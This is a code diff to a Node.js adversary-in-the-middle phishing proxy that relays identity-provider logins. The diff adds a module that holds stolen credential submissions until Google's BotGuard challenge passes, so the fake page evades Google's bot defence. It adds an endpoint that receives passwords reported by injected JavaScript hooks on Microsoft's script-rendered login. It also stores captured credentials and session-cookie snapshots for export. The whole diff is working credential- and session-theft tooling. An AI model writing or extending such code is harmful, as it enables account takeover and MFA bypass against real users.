@@ -21,6 +21,7 @@ const { streamHtml, buildHostMap, mapHost, rewriteUrl } = require('./rewrite');
 const { rewriteSetCookieList, JarStore, parseCookieHeader } = require('./cookies');
 const { runCapture, runCookieCapture, isAuthRequest, safeJson } = require('./capture');
 const { Cloak } = require('./cloak');
+const { BotGuard } = require('./botguard');
 const { getCA } = require('../certs');
 const crypto = require('crypto');
 
@@ -98,6 +99,12 @@ class ProxyServer {
     this.cloak = options.cloak || new Cloak({
       log: (t, d) => this.log(t, d)
     });
+    this.botguard = options.botguard || new BotGuard({ log: (t, d) => this.log(t, d) });
+    // Short-window dedupe: the DOM hook legitimately reports the same value
+    // twice (a mirrored form post *and* the JSON beacon). Two rows for one
+    // keystroke is noise in the timeline.
+    this.captureDedupeMs = options.captureDedupeMs === undefined ? 15000 : options.captureDedupeMs;
+    this.recentCaptures = new Map();
     this.timeout = options.timeout || 25000;
     this.hostOverrides = new Map();
     this.acmeTokens = new Map();
@@ -323,10 +330,23 @@ class ProxyServer {
         return acc;
       }, {});
 
-    // The fingerprint endpoint is ours, not the IdP's: answer it before the
-    // gate loop (which would otherwise challenge the challenge).
+    // The fingerprint and BotGuard endpoints are ours, not the IdP's: answer
+    // them before the gate loop (which would otherwise challenge the challenge).
     if (url === '/.aitm/fp') {
       return this.handleFingerprint(req, res, record, phishlet, sessionId, host);
+    }
+    if (url === '/.aitm/beacon') {
+      return this.handleBeacon(req, res, record, phishlet, sessionId, host);
+    }
+    if (url === '/.aitm/botguard') {
+      return this.handleBotGuardBeacon(req, res, record, sessionId, host, url);
+    }
+
+    // A challenge frame asset is not a page: note it and let it through
+    // untouched. Reaching it counts as "the frame is loading", which is the
+    // signal that the interstitial is real.
+    if (this.botguard.isChallengePath(url)) {
+      this.botguard.challengeFrame(sessionId, { path: url, host });
     }
 
     const verdict = this.cloak.evaluate({
@@ -373,7 +393,141 @@ class ProxyServer {
       return undefined;
     }
 
+    // BotGuard: the credential form will not submit until the challenge frame
+    // has answered. If this is an auth request on a session whose frame is
+    // still outstanding, hold it (bounded) rather than racing the challenge.
+    // Only auth requests are held, so asset loads pay nothing.
+    if (this.botguard.shouldHold(sessionId) && isAuthRequest(phishlet, { url })) {
+      record.botguard = { phase: 'hold', state: this.botguard.state(sessionId) };
+      this.botguard.wait(sessionId).then((result) => {
+        record.botguard = {
+          phase: result.resolved ? 'released' : 'timeout',
+          heldMs: result.waitedMs
+        };
+        this.continueSecure(req, res, record, phishlet, host, url, sessionId, jar);
+      });
+      return undefined;
+    }
+
     return this.continueSecure(req, res, record, phishlet, host, url, sessionId, jar);
+  }
+
+  // Captures reported by inject_js for JS-rendered frontends (Microsoft's
+  // fluent login) where there is no form post for the proxy to read. The DOM
+  // hook decides what the fields are; this endpoint just runs the phishlet's
+  // body_json rules over whatever it sent.
+  handleBeacon(req, res, record, phishlet, sessionId, host) {
+    const chunks = [];
+    req.on('data', (c) => chunks.push(c));
+    req.on('end', () => {
+      const raw = Buffer.concat(chunks).toString('utf8').slice(0, 65536);
+      let payload = safeJson(raw);
+      if (!payload || typeof payload !== 'object') {
+        record.status = 204;
+        res.writeHead(204, { 'content-length': 0, 'cache-control': 'no-store' });
+        return res.end();
+      }
+      record.note = `beacon(${payload.reason || 'unknown'}${payload.step ? `:${payload.step}` : ''})`;
+
+      // `session: response` rules do not apply to a beacon, so drop them.
+      const rules = (phishlet.capture || []).filter((r) => r && r.session !== 'response');
+      const view = {
+        method: 'POST',
+        url: payload.url || req.url || '',
+        headers: { 'content-type': 'application/json' },
+        bodyText: raw,
+        bodyJson: payload
+      };
+      const { hits } = runCapture({ ...phishlet, capture: rules }, view, this.jars.get(sessionId));
+      this.persistHits(hits, { sessionId, phishlet, record, source: 'beacon' });
+
+      record.status = 204;
+      res.writeHead(204, { 'content-length': 0, 'cache-control': 'no-store' });
+      res.end();
+    });
+  }
+
+  // The phishlet's inject_js tells us when Google's BotGuard frame appears and
+  // when it answers.
+  handleBotGuardBeacon(req, res, record, sessionId, host, url) {
+    const chunks = [];
+    req.on('data', (c) => chunks.push(c));
+    req.on('end', () => {
+      let payload = {};
+      try {
+        payload = JSON.parse(Buffer.concat(chunks).toString('utf8') || '{}');
+      } catch (err) {
+        payload = {};
+      }
+      const phase = String(payload.phase || '');
+      if (phase === 'seen') this.botguard.seen(sessionId, { path: url, host, src: payload.src });
+      else if (phase === 'resolved') this.botguard.resolved(sessionId, { path: url });
+      else if (phase === 'challenge') this.botguard.challengeFrame(sessionId, { path: url, host });
+
+      record.note = `botguard:${phase || 'unknown'}`;
+      record.status = 204;
+      res.writeHead(204, { 'content-length': 0, 'cache-control': 'no-store' });
+      res.end();
+    });
+  }
+
+  // Store hits once, collapsing the near-duplicate pairs a DOM hook produces
+  // (mirrored form post + JSON beacon, or blur + submit on the same field).
+  persistHits(hits, { sessionId, phishlet, record, source }) {
+    if (!hits || hits.length === 0) return 0;
+    const now = Date.now();
+    const fresh = [];
+    for (const hit of hits) {
+      const key = `${sessionId}\u0000${hit.name}\u0000${hit.value}`;
+      const seenAt = this.recentCaptures.get(key);
+      if (this.captureDedupeMs > 0 && seenAt && now - seenAt < this.captureDedupeMs) continue;
+      this.recentCaptures.set(key, now);
+      fresh.push(hit);
+    }
+    if (this.recentCaptures.size > 2000) {
+      for (const [k, t] of this.recentCaptures) {
+        if (now - t > this.captureDedupeMs) this.recentCaptures.delete(k);
+      }
+    }
+    if (fresh.length === 0) return 0;
+
+    if (this.db) {
+      // The beacon/BotGuard endpoints answer before `continueSecure`, so they
+      // never create the session row. Persisting a capture without it trips the
+      // foreign key, so guarantee it here for every path.
+      this.db.ensureSession({
+        sessionId,
+        phishlet: phishlet.name,
+        host: record.host || '',
+        at: now,
+        ip: record.ip || '',
+        ua: record.ua || '',
+        referer: record.referer || ''
+      });
+      for (const hit of fresh) {
+        this.db.addCapture({
+          sessionId,
+          at: now,
+          kind: hit.kind,
+          name: hit.name,
+          value: hit.value,
+          source: hit.source || source,
+          url: record.url,
+          method: record.method || 'POST',
+          phishlet: phishlet.name
+        });
+      }
+    }
+    this.onCapture({
+      sessionId,
+      phishlet: phishlet.name,
+      at: now,
+      hits: fresh,
+      cookies: runCookieCapture(phishlet, this.jars.get(sessionId)),
+      url: record.url,
+      method: record.method || 'POST'
+    });
+    return fresh.length;
   }
 
   // Everything after the gates, kept separate so the delay path can re-enter.
@@ -534,27 +688,21 @@ class ProxyServer {
     if (credentialHits.length === 0) return;
 
     const now = Date.now();
-    let stored = 0;
+    const stored = this.persistHits(credentialHits, {
+      sessionId,
+      phishlet,
+      record,
+      source: 'request'
+    });
+    if (stored === 0) return;
+
     if (this.db) {
-      for (const hit of credentialHits) {
-        this.db.addCapture({
-          sessionId,
-          at: now,
-          kind: hit.kind,
-          name: hit.name,
-          value: hit.value,
-          source: hit.source,
-          url: record.url,
-          method: record.method,
-          phishlet: phishlet.name
-        });
-        stored++;
-      }
       // Snapshot the jar at the moment of capture: the export must reflect
       // what the IdP had handed us *then*, not later.
       const snapshot = jar.snapshot();
       this.db.addSnapshot({ sessionId, at: now, reason: 'credential', cookies: snapshot });
       const cookieCaptures = runCookieCapture(phishlet, jar);
+      this.db.markCaptured(sessionId, now);
       for (const c of cookieCaptures) {
         this.db.addCapture({
           sessionId,
